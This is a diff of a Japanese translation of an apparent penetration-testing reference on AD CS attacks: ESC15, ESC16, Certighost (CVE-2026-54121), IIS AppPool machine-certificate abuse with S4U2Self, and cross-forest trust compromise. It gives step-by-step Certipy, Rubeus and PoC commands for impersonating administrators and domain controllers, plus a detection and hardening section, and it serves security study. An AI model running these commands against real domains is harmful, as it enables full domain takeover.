-さまざまな攻撃シナリオにおける、より具体的な攻撃手法については、以下を参照してください: [adcs-esc14-abuse-technique](https://posts.specterops.io/adcs-esc14-abuse-technique-333a004dc2b9#aca0)。<sup>[[13]](#references)</sup>
+さまざまな攻撃シナリオにおける、より具体的な攻撃手法については、以下を参照してください：[adcs-esc14-abuse-technique](https://posts.specterops.io/adcs-esc14-abuse-technique-333a004dc2b9#aca0)。<sup>[[13]](#references)</sup>
 
-## EKUwu Application Policies(CVE-2024-49019) - ESC15
+## <span class="translation-source-anchor" id="ekuwu-application-policiescve-2024-49019---esc15"></span>EKUwu アプリケーション ポリシー（CVE-2024-49019）- ESC15
 
-### 説明
+### <span class="translation-source-anchor" id="explanation-16"></span>解説
 
-[ESC15の元となった調査](https://trustedsec.com/blog/ekuwu-not-just-another-ad-cs-esc)では、V1 templateへのリクエストで指定されたapplication policiesが、**パッチ未適用の発行CA**で設定済みのExtended Key Usageを上書きできる仕組みを解説しています。<sup>[[15]](#references)</sup> また、候補となるtemplateは公開済みで登録可能であり、必要なsubject/request propertiesを許可し、承認や署名の必須条件によってブロックされない必要があります。登録権限があるだけでは、悪用可能であることの証明にはなりません。Certificate Request Agentの利用には、適切な2つ目のtemplateや登録エージェントの制限が関係する場合もあります。この攻撃経路を主張する前に、CAのパッチ適用状況と証明書の発行結果を確認してください。
+[ESC15の元となる研究](https://trustedsec.com/blog/ekuwu-not-just-another-ad-cs-esc)では、V1テンプレートの要求で指定されたアプリケーション ポリシーが、設定済みの拡張キー使用法を上書きできる仕組みを説明しています。**未修正の発行 CA**。<sup>[[15]](#references)</sup>候補にはさらに、必要なサブジェクト／要求プロパティを許可し、承認や署名の必須条件による妨げがない、公開済みで登録可能なテンプレートが必要です。登録権限があるだけでは、悪用された証拠にはなりません。証明書要求エージェントの使用には、適切な2つ目のテンプレートと登録エージェントに対する制限が関係する場合もあります。この経路が成立すると主張する前に、CAのパッチ適用状況と発行結果を確認してください。
 
-### 悪用
+### <span class="translation-source-anchor" id="abuse-7"></span>悪用
 
-[Certipyの権限昇格に関するドキュメント](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc15-arbitrary-application-policy-injection-in-v1-templates-cve-2024-49019-ekuwu)に、より詳しい使用例があります。<sup>[[14]](#references)</sup>
+[Certipy の権限昇格に関するドキュメント](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc15-arbitrary-application-policy-injection-in-v1-templates-cve-2024-49019-ekuwu)には、より詳細な使用例が記載されています。<sup>[[14]](#references)</sup>
 
 
-Certipyの`find`コマンドを使うと、CAにパッチが適用されていない場合に、ESC15の影響を受ける可能性があるV1 templateを特定できます。
+Certipy の `find` コマンドを使用すると、CA にパッチが適用されていない場合に ESC15 の影響を受ける可能性がある V1 テンプレートを特定できます。
 
 ```bash
 certipy find -username cccc@aaa.htb -password aaaaaa -dc-ip 10.0.0.100
 ```
 
-#### シナリオ A: Schannel 経由の直接なりすまし
+#### <span class="translation-source-anchor" id="scenario-a-direct-impersonation-via-schannel"></span>シナリオ A: Schannel を介した直接的ななりすまし
 
-**ステップ 1: 「Client Authentication」Application Policy と対象の UPN を注入して証明書を要求する。** 攻撃者 `attacker@corp.local` は、登録者がサブジェクトを指定できる V1 テンプレート「WebServer」を使用して、`administrator@corp.local` を標的にする。
+**ステップ 1:「Client Authentication」アプリケーション ポリシーと対象の UPN を注入して証明書を要求する。** 攻撃者 `attacker@corp.local` は、登録者が指定するサブジェクトを許可する V1 テンプレート「WebServer」を使用して、`administrator@corp.local` を標的にします。
 
 ```bash
 certipy req \
@@ -919,19 +919,19 @@ certipy req \
     -application-policies 'Client Authentication'
 ```
 
-- `-template 'WebServer'`: "Enrollee supplies subject" が設定された脆弱な V1 template。
-- `-application-policies 'Client Authentication'`: CSR の Application Policies extension に OID `1.3.6.1.5.5.7.3.2` を挿入します。
-- `-upn 'administrator@corp.local'`: なりすまし用に SAN の UPN を設定します。
+- `-template 'WebServer'`：「申請者がサブジェクトを指定」が有効になっている脆弱な V1 テンプレート。
+- `-application-policies 'Client Authentication'`: CSR の Application Policies 拡張に OID `1.3.6.1.5.5.7.3.2` を挿入します。
+- `-upn 'administrator@corp.local'`: なりすまし用にSAN内のUPNを設定します。
 
-**Step 2: 取得した証明書を使って Schannel（LDAPS）経由で認証します。**
+**手順 2: 取得した証明書を使用して Schannel（LDAPS）経由で認証します。**
 
 ```bash
 certipy auth -pfx 'administrator.pfx' -dc-ip '10.0.0.100' -ldap-shell
 ```
 
-#### Scenario B: Enrollment Agent の悪用による PKINIT/Kerberos Impersonation
+#### <span class="translation-source-anchor" id="scenario-b-pkinitkerberos-impersonation-via-enrollment-agent-abuse"></span>シナリオ B：登録エージェントの悪用による PKINIT/Kerberos なりすまし
 
-**Step 1: V1 template（「Enrollee supplies subject」）から証明書を要求し、「Certificate Request Agent」Application Policy を注入します。** この証明書は、攻撃者（`attacker@corp.local`）が Enrollment Agent になるためのものです。目的は Agent の権限を得ることなので、ここでは攻撃者自身の ID に UPN を指定しません。
+**ステップ 1：「Certificate Request Agent」のアプリケーション ポリシーを挿入して、V1 テンプレート（「Enrollee supplies subject」）から証明書を要求します。** この証明書は、攻撃者（`attacker@corp.local`）が登録エージェントになるためのものです。ここでは、目的がエージェント機能の取得であるため、攻撃者自身の ID に UPN は指定しません。
 
 ```bash
 certipy req \
@@ -941,9 +941,9 @@ certipy req \
     -application-policies 'Certificate Request Agent'
 ```
 
-- `-application-policies 'Certificate Request Agent'`: OID `1.3.6.1.4.1.311.20.2.1`を注入します。
+- `-application-policies 'Certificate Request Agent'`：OID `1.3.6.1.4.1.311.20.2.1` を挿入します。
 
-**ステップ 2:「agent」証明書を使用して、特権を持つターゲットユーザーに代わって証明書を要求します。** これはESC3に似た手順で、ステップ 1の証明書をagent証明書として使用します。
+**ステップ 2：「エージェント」証明書を使用して、特権ユーザーに代わって証明書を要求します。** これは ESC3 に似た手順で、ステップ 1 の証明書をエージェント証明書として使用します。
 
 ```bash
 certipy req \
@@ -953,31 +953,31 @@ certipy req \
     -pfx 'attacker.pfx' -on-behalf-of 'CORP\Administrator'
 ```
 
-**Step 3: "on-behalf-of" 証明書を使用して、特権ユーザーとして認証する。**
+**ステップ 3：「代理」証明書を使用して、特権ユーザーとして認証します。**
 
 ```bash
 certipy auth -pfx 'administrator.pfx' -dc-ip '10.0.0.100'
 ```
 
-## CA で Security Extension が無効（全体）-ESC16
+## <span class="translation-source-anchor" id="security-extension-disabled-on-ca-globally-esc16"></span>CA でセキュリティ拡張機能が無効（グローバル）-ESC16
 
-### 説明
+### <span class="translation-source-anchor" id="explanation-17"></span>解説
 
-**ESC16（szOID_NTDS_CA_SECURITY_EXT Extension の欠如による権限昇格）**は、CA 全体で **szOID_NTDS_CA_SECURITY_EXT** SID extension を抑制する設定を指します。これは設定上の指標であり、証明書を使って別のアカウントとして認証できることの証明ではありません。なりすましには、該当アカウントの属性またはマッピングを制御できること、クライアント認証に使用でき、登録可能なテンプレートがあること、さらに実際のドメインコントローラーまたはサービスが受け入れる証明書マッピング経路があることも必要です。Full Enforcement のパッチ適用済み KDC は、別の強力なマッピングがない限り SID extension のない証明書を拒否します。以下の UPN のみを使う Kerberos 手順は、弱いマッピングを引き続き受け入れる古い KDC または互換モードの KDC に適用されます。[Microsoft の証明書マッピングと適用に関するガイダンス](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers)を参照してください。
+**ESC16（szOID_NTDS_CA_SECURITY_EXT 拡張機能の欠落による権限昇格）** は、CA 全体で **szOID_NTDS_CA_SECURITY_EXT** SID 拡張機能が抑制されていることを示します。これは構成上の指標であり、証明書が別のアカウントとして認証できることの証明ではありません。なりすましには、関連するアカウント属性またはマッピングの制御、登録可能なクライアント認証テンプレート、および実際のドメイン コントローラーまたはサービスが受け入れる証明書マッピング経路も必要です。完全適用モードのパッチ適用済み KDC は、別の強力なマッピングがない限り、SID 拡張機能を含まない証明書を拒否します。以下の UPN のみを使用する Kerberos 手順は、弱いマッピングを引き続き受け入れる古い KDC または互換モードの KDC に適用されます。[Microsoft の証明書マッピングと適用に関するガイダンス](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers)を参照してください。
 
-詳細な原則については、こちらの記事も参照してください：https://medium.com/@muneebnawaz3849/ad-cs-esc16-misconfiguration-and-exploitation-9264e022a8c6<sup>[[16]](#references)</sup>
+詳細な原則については、こちらの記事も参照してください。https://medium.com/@muneebnawaz3849/ad-cs-esc16-misconfiguration-and-exploitation-9264e022a8c6<sup>[[16]](#references)</sup>
 
-### 悪用
+### <span class="translation-source-anchor" id="abuse-8"></span>悪用
 
-以下の、UPN のみを使う Kerberos の歴史的な例は、[Certipy の ESC16 ドキュメント](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc16-security-extension-disabled-on-ca-globally)に基づいています。この例には、生成される弱いマッピングを引き続き受け入れる KDC が必要です。`StrongCertificateBindingEnforcement=1` は、2025 年 9 月 9 日の Windows セキュリティ更新プログラム以降、サポートされている上書き設定ではありません。<sup>[[14]](#references)</sup>
+以下の UPN のみを使用する Kerberos の歴史的な例は、[Certipy の ESC16 ドキュメント](https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc16-security-extension-disabled-on-ca-globally)に基づいています。生成された弱いマッピングを引き続き受け入れる KDC が必要です。`StrongCertificateBindingEnforcement=1` は、2025 年 9 月 9 日の Windows セキュリティ更新プログラム以降、サポートされる回避策ではありません。<sup>[[14]](#references)</sup>
 
-Active Directory Certificate Services (AD CS) 環境が **ESC16** に対して脆弱かどうかを特定するには、以下を実行します。
+Active Directory 証明書サービス（AD CS）環境が**ESC16**に対して脆弱かどうかを特定するには
 
 ```bash
 certipy find -u 'attacker@corp.local' -p '' -dc-ip 10.0.0.100 -stdout -vulnerable
 ```
 
-**ステップ 1: 被害者アカウントの初期 UPN を読み取る（任意 - 復元用）。  
+**ステップ 1：被害者アカウントの初期 UPN を読み取ります（任意：復元用）。**
 
 
 ```bash
@@ -987,7 +987,7 @@ certipy account \
     read
 ```
 
-**ステップ 2: 被害者アカウントの UPN を、ターゲット管理者の `sAMAccountName` に更新します。  
+**ステップ 2：被害者アカウントの UPN を、対象の管理者の `sAMAccountName` に更新します。**
 
 ```bash
 certipy account \
@@ -996,7 +996,7 @@ certipy account \
     -user 'victim' update
 ```
 
-**Step 3: (必要な場合) 「victim」アカウントの認証情報を取得する（例: Shadow Credentials を使用）。**
+**ステップ 3：（必要な場合）「被害者」アカウントの資格情報を取得します（例：Shadow Credentials 経由）。**
 
 ```shell
 certipy shadow \
@@ -1005,13 +1005,13 @@ certipy shadow \
     auto
 ```
 
-**Step 4: ESC16-configured CAで、アカウントがenrollできるクライアント認証テンプレート（例:「User」）から「victim」ユーザーとして証明書を要求します。** CAは発行した証明書からSID security extensionを省略しますが、これだけでは利用可能な認証マッピングが確立されたことにはなりません。Kerberos credential cacheの環境変数を設定します（shell command）：
+**ステップ 4：ESC16 が設定された CA 上で、「被害者」ユーザーとして、そのアカウントが登録可能なクライアント認証テンプレート（例：「User」）から証明書を要求します。** CA は発行する証明書から SID セキュリティ拡張機能を省略しますが、ただし、これだけでは使用可能な認証マッピングが確立されたことにはなりません。Kerberos 資格情報キャッシュの環境変数を設定します（シェル コマンド）：
 
 ```bash
 export KRB5CCNAME=victim.ccache
 ```
 
-次に証明書を要求します:
+次に証明書を要求します。
 
 ```bash
 certipy req \
@@ -1020,7 +1020,7 @@ certipy req \
     -template 'User'
 ```
 
-**手順 5: 「victim」アカウントのUPNを元に戻します。**
+**手順 5: 「victim」アカウントの UPN を元に戻します。**
 
 ```bash
 certipy account \
@@ -1029,7 +1029,7 @@ certipy account \
     -user 'victim' update
 ```
 
-**Step 6: この弱いマッピングを受け入れる古い KDC または互換モードの KDC で、対象の administrator として認証します。**
+**手順 6: この弱いマッピングを受け入れる旧バージョンまたは互換モードの KDC で、対象の管理者として認証します。**
 
 ```bash
 certipy auth \
@@ -1037,84 +1037,84 @@ certipy auth \
     -username 'administrator' -domain 'corp.local'
 ```
 
-## Rogue LDAP/LSA chase callback ID置換 (Certighost / CVE-2026-54121)
+## <span class="translation-source-anchor" id="rogue-ldaplsa-chase-callback-identity-substitution-certighost--cve-2026-54121"></span>不正な LDAP/LSA チェイスによるコールバック ID の置換（Certighost / CVE-2026-54121）
 
-### 説明
+### <span class="translation-source-anchor" id="explanation-18"></span>解説
 
-**Certighost** は、CAが発行する証明書に記載するIDを解決する際、要求者が指定した属性を信頼する **AD CS enrollment chase / callback path** を悪用します。公開PoCでは、細工したリクエストに次の属性を含めます:<sup>[[1]](#references)[[2]](#references)</sup>
+**Certighost** は、CA が要求者指定のリクエスト属性を信頼し、発行する証明書に含める ID を解決する **AD CS 登録チェイス／コールバック経路**を悪用します。公開 PoC の細工されたリクエストには、次の値が含まれています。<sup>[[1]](#references)[[2]](#references)</sup>
 
-- **`cdc`**: CAが接続する、攻撃者が制御するホスト/IP
-- **`rmd`**: なりすます対象の **Domain Controller DNS name**
+- **`cdc`**: CA が接続する、攻撃者が制御するホスト／IP
+- **`rmd`**: なりすます対象の **ドメインコントローラーの DNS 名**
 
-CAがこのchaseに従うと、**SMB/LSA (`445`)** と **LDAP (`389`)** 経由で攻撃者に接続します。攻撃者は **実在するmachine account**（通常はデフォルトの **`ms-DS-MachineAccountQuota`** を利用して作成）を使用するため、callbackセッションは有効なdomain principalとして認証されます。一方、偽装サービスは代わりに **対象DC** のID属性を返します:
+CA がこのチェイスをたどると、攻撃者に **SMB/LSA (`445`)** および **LDAP (`389`)** 経由で接続します。攻撃者は**実在するコンピューターアカウント**（通常は既定の **`ms-DS-MachineAccountQuota`** を利用して作成）を使い、コールバックセッションを有効なドメインプリンシパルとして認証させます。しかし、不正なサービスは代わりに**対象 DC**の ID 属性を返します。
 
 - `sAMAccountName`
 - `objectSid` / SID
 - `dNSHostName`
 
-CAが **返されたIDと認証済みcallback principalを暗号学的に結び付けて検証しない** 場合、セッションが攻撃者の制御するmachine accountとして認証されていても、**Domain Controller** 用の証明書を発行する可能性があります。この点で、この脆弱性は概念的に **Certifried** とは異なります。攻撃者は `dNSHostName` などのAD属性を書き換えるのではなく、**CA callbackによるID解決時にIDデータを置き換えます**。<sup>[[2]](#references)</sup>
+CA が**返された ID を認証済みのコールバックプリンシパルに暗号学的に結び付けていない**場合、セッションが攻撃者の制御するコンピューターアカウントとして認証されているにもかかわらず、**ドメインコントローラー**の証明書を発行する可能性があります。この点で、このバグは概念的に**Certifried**とは異なります。`dNSHostName` などの AD 属性を書き換えるのではなく、攻撃者は**CA のコールバック時の ID 解決中に ID データを差し替えます**。<sup>[[2]](#references)</sup>
 
 **有用な前提条件:**
 
-- 低権限の **domain credentials**
-- computer accountを **作成または再利用する** 能力
-- **CA** から攻撃者が制御する **`389` と `445`** へのネットワーク到達性
-- 脆弱な / 未修正のCA request path（**2026年7月14日** のMicrosoft updateでは、**`cdc` のDC検証** と **解決されたSIDの比較** が追加されました）
+- 低い権限の**ドメイン資格情報**
+- **コンピューターアカウントを作成または再利用する**能力
+- **CA** から攻撃者が制御する **ポート `389` および `445`** へのネットワーク到達性
+- 脆弱な／未修正の CA リクエスト経路（Microsoft の **2026 年 7 月 14 日**の更新では、**`cdc` の DC 検証**と**解決された SID との比較**が追加されました）
 
-取得した **`.pfx`** は **PKINIT** に使用でき、**`.ccache`** を生成できます。公開PoCの手順では、さらに **対象DCのNT hash** も取得できます。通常、これで **domainを完全に侵害** できます。
+生成された **`.pfx`** は **PKINIT** に使用でき、**`.ccache`** を生成し、公開 PoC の手順では**対象 DC の NT ハッシュ**も取得できます。これは通常、**ドメイン全体の完全な侵害**に十分です。
 
-### 悪用
+### <span class="translation-source-anchor" id="abuse-9"></span>悪用
 
-公開PoCは一連の手順を自動化します:<sup>[[1]](#references)</sup>
+公開 PoC は一連の手順全体を自動化します。<sup>[[1]](#references)</sup>
 
-1. 攻撃者が制御する **machine account** を作成または再利用します。
-2. `389` と `445` で **rogue LDAPおよびSMB/LSA listener** を起動します。
-3. 攻撃者が制御する **`cdc`** 属性と、対象を示す **`rmd`** 属性を含む証明書要求を送信します。
-4. CAに制御下のmachine accountとしてrogue listenerへの認証を行わせ、IDの照会には **対象DC** の属性を返します。
-5. CA署名済みの **DC certificate** を受け取り、**PKINIT** に使用します。
+1. 攻撃者が制御する**コンピューターアカウント**を作成または再利用します。
+2. `389` および `445` で**不正な LDAP と SMB/LSA リスナー**を起動します。
+3. 攻撃者が制御する **`cdc`** 属性と、標的の **`rmd`** 属性を含む証明書要求を送信します。
+4. 不正なリスナーへの認証では、CAに制御下のマシンアカウントとして認証させ、IDの照会には**標的DC**の属性を返します。
+5. CA署名済みの**DC証明書**を受け取り、それを**PKINIT**に使用します。
 
 ```bash
 sudo python3 certighost.py -d playground.local -u lowpriv -p 'Password1234' --dc-ip 192.168.1.10
 ```
 
-PoCで使えるランタイムフラグ:
+PoCで役立つ実行時フラグ：
 
-- `--listener <ip>`: `cdc`で通知するcallback IPを明示的に選択
-- `--computer-name <NAME$>`: 新しいものを作成せず、既存のmachine accountを再利用
+- `--listener <ip>`：`cdc`で通知するコールバックIPを明示的に指定する
+- `--computer-name <NAME$>`：新しいマシンアカウントを作成せず、既存のマシンアカウントを再利用する
 
-**運用上の注意:**
+**運用上の注意：**
 
-- PoCでは、**特権ポート**`389`と`445`にbindするため、**root**が必要です。
-- exploitに成功すると、ローカルに**DC `.pfx`**と**Kerberos `.ccache`**が書き込まれます。
-- 証明書は**Domain Controller account**にマッピングされるため、その後の操作には**certificate-based Kerberos auth**、**DCSync**、復元した**machine NT hash**の再利用などがあります。<sup>[[2]](#references)</sup>
+- **root**が必要です。**特権ポート**の`389`および`445`にバインドするためです。
+- 悪用に成功すると、ローカルに**DC `.pfx`** と**Kerberos `.ccache`** が書き込まれます。
+- 証明書は**ドメインコントローラーのアカウント**にマッピングされるため、その後の操作には**証明書ベースのKerberos認証**、**DCSync**、復元した**マシンのNTハッシュ**の再利用などが含まれます。<sup>[[2]](#references)</sup>
 
-## IIS AppPoolから同一ホストのAdministratorへの昇格
+## <span class="translation-source-anchor" id="iis-apppool-machine-enrollment-to-same-host-administrator"></span>IIS AppPoolから同一ホストのAdministratorへのマシン登録
 
-`ApplicationPoolIdentity`として動作するIIS poolは、ネットワークリソースへのアウトバウンドアクセスにホストの**computer account**を使用します。そのため、`IIS AppPool\<POOL>`としてコード実行できる場合、ローカルトークンの権限は低いままでも、CAが`HOST$`として認証するAD CSリクエストを送信できます。これはアウトバウンドIDの切り替えであり、トークンの偽装やPotato型のローカル昇格ではありません。<sup>[[19]](#references)[[20]](#references)</sup>
+`ApplicationPoolIdentity`として実行されるIISプールは、ネットワークリソースへの外部アクセスに、ホストの**コンピューターアカウント**を使用します。したがって、`IIS AppPool\<POOL>`としてのコード実行では、ローカルトークンの権限は低いままですが、CAに`HOST$`として認証させるAD CS要求を送信できます。これは外向きのID遷移であり、トークン偽装でも、Potato系のローカル権限昇格でもありません。<sup>[[19]](#references)[[20]](#references)</sup>
 
-このチェーンには、ドメイン参加済みのIISホスト、RPC経由で到達可能なEnterprise CA、computerにenrollment権限が付与された公開済みのmachine-authentication template、PKINITのサポート、KDC/SMBへの到達性が必要です。カスタムpool identityではアウトバウンドprincipalが変わるため、`HOST$`だと想定する前に、poolが実際に`ApplicationPoolIdentity`を使っていることを確認してください。<sup>[[19]](#references)[[20]](#references)</sup>
+この手順には、ドメイン参加済みのIISホスト、RPC経由で到達可能なEnterprise CA、コンピューターに登録権限のある公開済みマシン認証テンプレート、PKINITのサポート、およびKDC/SMBへの到達性が必要です。カスタムプールIDを設定すると外向きのプリンシパルが変わるため、`HOST$`と決めつける前に、プールが実際に`ApplicationPoolIdentity`を使っていることを確認してください。<sup>[[19]](#references)[[20]](#references)</sup>
 
-### 攻撃者が制御する鍵によるenrollment
+### <span class="translation-source-anchor" id="attacker-controlled-key-enrollment"></span>攻撃者が制御する鍵を使った登録
 
-IISサーバー以外の場所で鍵ペアとCSRを生成し、秘密鍵は手元に保持してください。侵害したworkerから送信するのは**CSRのみ**です。[Certi-Bhai ASPX PoC](https://github.com/incredibleindishell/Certi-Bhai/blob/main/IIS_Privilege_escalation/cert.aspx)は`CertificateAuthority.Request`をインスタンス化し、`CertificateTemplate:Machine`を設定して、`ICertRequest::Submit`を呼び出し、発行された証明書を返します。CA設定文字列`CAHOST\CA-NAME`を使用してください。通常の`Machine` templateはADからsubjectを構築するため、requesterがsubject/SANデータを指定する必要はありません。<sup>[[18]](#references)[[19]](#references)[[21]](#references)</sup>
+鍵ペアとCSRはIISサーバー以外で生成し、秘密鍵を保管します。侵害したワーカーから送信するのは**CSRのみ**です。[Certi-Bhai ASPX PoC](https://github.com/incredibleindishell/Certi-Bhai/blob/main/IIS_Privilege_escalation/cert.aspx)は`CertificateAuthority.Request`をインスタンス化し、`CertificateTemplate:Machine`を設定して`ICertRequest::Submit`を呼び出し、発行された証明書を返します。CA構成文字列`CAHOST\CA-NAME`を使用します。通常の`Machine`テンプレートではADからサブジェクトが構築されるため、要求者がサブジェクト/SANデータを指定する必要はありません。<sup>[[18]](#references)[[19]](#references)[[21]](#references)</sup>
 
-返された証明書を、**対応する保持済みの鍵**と組み合わせてください。`certutil -MergePFX machine_cert.cer machine_cert.pfx`が機能するのは、Windowsが証明書をアクセス可能な秘密鍵にすでに関連付けられる場合のみです。別々のPEMファイルの場合は、PKCS#12を明示的に作成してください:<sup>[[19]](#references)[[23]](#references)</sup>
+返された証明書を**対応する保管済みの鍵**と組み合わせます。`certutil -MergePFX machine_cert.cer machine_cert.pfx`が機能するのは、Windowsが証明書をアクセス可能な秘密鍵にすでに関連付けられる場合に限られます。PEMファイルが別々の場合は、PKCS#12を明示的に作成します：<sup>[[19]](#references)[[23]](#references)</sup>
 
 ```bash
 openssl pkcs12 -export -in machine_cert.cer -inkey machine_cert.key \
   -out machine_cert.pfx -name 'HOST$'
 ```
 
-PFXをPKINITに使用し、取得したcomputer TGTはすぐにinjectせず、base64形式で保持します。<sup>[[5]](#references)[[19]](#references)</sup>
+PFXをPKINITに使用し、返されたコンピューターTGTはすぐに注入せず、Base64形式で保持します：<sup>[[5]](#references)[[19]](#references)</sup>
 
 ```powershell
 Rubeus.exe asktgt /user:HOST$ /domain:DOMAIN /certificate:machine_cert.pfx `
   /password:PFX_PASSWORD /nowrap
 ```
 
-### S4U2Selfと同一ホスト上のサービス置換
+### <span class="translation-source-anchor" id="s4u2self-plus-same-host-service-substitution"></span>S4U2Selfと同一ホスト上のサービス置換
 
-S4U2Selfを使うと、サービスは別ユーザーの認可データを含む、自分自身宛てのチケットを取得できます。コンピューターのTGTがあれば、Rubeusで特権ユーザー用のチケットを要求し、返されたKRB-CRED内のサービス名をCIFSに書き換えて、インジェクトできます。これはローカルで「自分自身に委任する」プリミティブであり、S4U2Proxyや`msDS-AllowedToDelegateTo`エントリは必要ありません。<sup>[[5]](#references)[[17]](#references)[[22]](#references)</sup>
+S4U2Selfにより、サービスは別のユーザーの認可データを含む、自分自身**宛て**のチケットを取得できます。コンピューターのTGTを使うと、Rubeusは特権ユーザー用のチケットを要求し、返されたKRB-CRED内のサービス名をCIFSに書き換えて、インジェクトできます。これはローカルな「自分自身への委任」プリミティブです。S4U2Proxyも`msDS-AllowedToDelegateTo`エントリも必要ありません。<sup>[[5]](#references)[[17]](#references)[[22]](#references)</sup>
 
 ```powershell
 Rubeus.exe s4u /self /impersonateuser:Administrator `
@@ -1124,56 +1124,56 @@ klist
 dir \\HOST.DOMAIN\C$
 ```
 
-置換された ticket は、**同じコンピューターアカウント／key**（ここでは `HOST` 上の CIFS）で実行されるサービスのみで使用できます。ドメイン内の他のコンピューターでも使える Administrator ticket ではありません。また、ここで示した結果は、Administrator としての特権 SMB／filesystem access です。ローカルの `NT AUTHORITY\SYSTEM` プロセスを取得するには、別途 remote-execution の手順が必要です。<sup>[[5]](#references)[[17]](#references)[[19]](#references)</sup>
+置き換えたチケットを使用できるのは、**同じコンピューターアカウント／キー**上のサービス（ここでは`HOST`上のCIFS）に限られます。他のドメインマシンでも使える、再利用可能なAdministratorチケットではありません。また、実証されているのはAdministratorとしての特権付きSMB／ファイルシステムアクセスです。ローカルの`NT AUTHORITY\SYSTEM`プロセスを取得するには、別途リモート実行の手順が必要です。<sup>[[5]](#references)[[17]](#references)[[19]](#references)</sup>
 
-### 検知と hardening
+### <span class="translation-source-anchor" id="detection-and-hardening"></span>検知と強化
 
-- CA 上で、Certification Services のイベント **4886**（要求の受信）と **4887**（発行）を関連付け、IIS server アカウントによる予期しない `Machine` template の要求を検知します。<sup>[[19]](#references)[[24]](#references)</sup>
-- DC 上では、certificate pre-authentication が使われるとイベント **4768** に certificate のフィールドが含まれます。web-server アカウントによる通常と異なる PKINIT TGT 要求を alert 対象にします。続いて、特権を持つ偽装 identity と同じ host に関連する **4769** 要求を確認します。Rubeus の `/altservice` はクライアント側で KRB-CRED の service 名を書き換えるため、DC 側の 4769 service 名が `cifs` であることを必須条件にしないでください。<sup>[[5]](#references)[[25]](#references)[[26]](#references)</sup>
-- `w3wp.exe` による CA RPC endpoint への接続、予期しない ASPX ファイルの作成、Kerberos 認証を使った administrative share へのアクセス、secrets-dumping の活動を調査します。可能であれば app-tier から CA RPC/KDC/SMB へのアクセスを制限し、運用上不要なコンピューターの enrollment 権限や machine-authentication template を削除します。<sup>[[19]](#references)</sup>
+- CA上で、Certification Servicesのイベント**4886**（要求受信）と**4887**（発行）を関連付け、IISサーバーアカウントによる予期しない`Machine`テンプレート要求を検出します。<sup>[[19]](#references)[[24]](#references)</sup>
+- DCでは、証明書による事前認証が使われると、イベント**4768**に証明書フィールドが含まれます。Webサーバーアカウントによる通常と異なるPKINIT TGT要求にアラートを設定します。続いて、特権を持つ偽装対象のIDと同じホストが関与する**4769**要求を確認します。Rubeusの`/altservice`はクライアント側でKRB-CREDのサービス名を書き換えるため、DC側の4769サービス名が`cifs`であることを必須条件にしないでください。<sup>[[5]](#references)[[25]](#references)[[26]](#references)</sup>
+- `w3wp.exe`によるCA RPCエンドポイントへの接続、予期しないASPXファイルの作成、Kerberos認証を使った管理共有へのアクセス、シークレット窃取活動を捜索します。可能な場合は、アプリケーション層からCA RPC／KDC／SMBへのアクセスを制限し、運用上不要なコンピューター登録権限やマシン認証テンプレートを削除します。<sup>[[19]](#references)</sup>
 
-## 証明書を使った Forest の侵害について受動態で解説
+## <span class="translation-source-anchor" id="compromising-forests-with-certificates-explained-in-passive-voice"></span>受動態で解説する、証明書を利用したフォレスト侵害
 
-### 侵害された CA による Forest Trust の突破
+### <span class="translation-source-anchor" id="breaking-of-forest-trusts-by-compromised-cas"></span>侵害されたCAによるフォレスト信頼の破壊
 
-**cross-forest enrollment** の構成は、比較的容易に行えます。resource forest の **root CA certificate** は管理者によって **account forest に公開**され、resource forest の **enterprise CA** certificate は各 account forest の `NTAuthCertificates` および AIA container に **追加**されます。つまり、この構成により、resource forest の **CA は、その PKI を管理する他のすべての forest を完全に制御できる**ようになります。この CA が**攻撃者に侵害された場合**、resource forest と account forest のすべてのユーザーの certificate が**偽造される可能性があり**、その結果、forest のセキュリティ境界が破られます。<sup>[[6]](#references)</sup>
+**フォレスト間登録**の構成は、比較的簡単に行えるようになっています。リソースフォレストの**ルートCA証明書**は、管理者によってアカウントフォレストに**公開され**、リソースフォレストの**エンタープライズCA**証明書は、各アカウントフォレストの`NTAuthCertificates`およびAIAコンテナーに**追加されます**。つまり、この構成では、リソースフォレストの**CAに、そのCAがPKIを管理する他のすべてのフォレストに対する完全な制御権が与えられます**。このCAが**攻撃者に侵害された**場合、リソースフォレストとアカウントフォレストのすべてのユーザーの証明書を**攻撃者が偽造できる**ため、フォレストのセキュリティ境界が破られる可能性があります。<sup>[[6]](#references)</sup>
 
-### 外部 Principal に付与された Enrollment 権限
+### <span class="translation-source-anchor" id="enrollment-privileges-granted-to-foreign-principals"></span>外部プリンシパルに付与された登録権限
 
-複数の forest が存在する環境では、Enterprise CA が **Authenticated Users または外部 Principal**（Enterprise CA が属する forest の外部にいるユーザー／グループ）に **enrollment および edit 権限を許可する certificate template を公開している場合**、注意が必要です。\
-Trust を介して認証されると、AD によって **Authenticated Users SID** がユーザーの token に追加されます。そのため、ある domain に **Authenticated Users の enrollment 権限を許可する template を持つ Enterprise CA** がある場合、別の forest のユーザーがその template に **enrollment できる可能性があります**。同様に、template によって **外部 Principal に enrollment 権限が明示的に付与されている場合**、**forest 間の access-control 関係が作成され**、ある forest の Principal が別の forest の template に **enrollment できるようになります**。
+複数のフォレストがある環境では、**証明書テンプレートを公開し**、**Authenticated Usersまたは外部プリンシパル**（エンタープライズCAが属するフォレスト外のユーザー／グループ）に**登録および編集権限**を許可するエンタープライズCAに注意が必要です。\
+信頼関係を越えて認証が行われると、ADによって**Authenticated Users SID**がユーザーのトークンに追加されます。したがって、ドメインに**Authenticated Usersに登録権限を許可する**テンプレートを持つエンタープライズCAがある場合、別のフォレストのユーザーがそのテンプレートに**登録できる可能性があります**。同様に、テンプレートによって**外部プリンシパルに登録権限が明示的に付与されている**場合、**フォレスト間のアクセス制御関係が形成され**、あるフォレストのプリンシパルが別のフォレストのテンプレートに**登録できる**ようになります。
 
-どちらのケースでも、ある forest から別の forest への**攻撃対象領域が拡大**します。証明書 template の設定を攻撃者に悪用されると、外部 domain で追加の権限を取得されるおそれがあります。<sup>[[6]](#references)</sup>
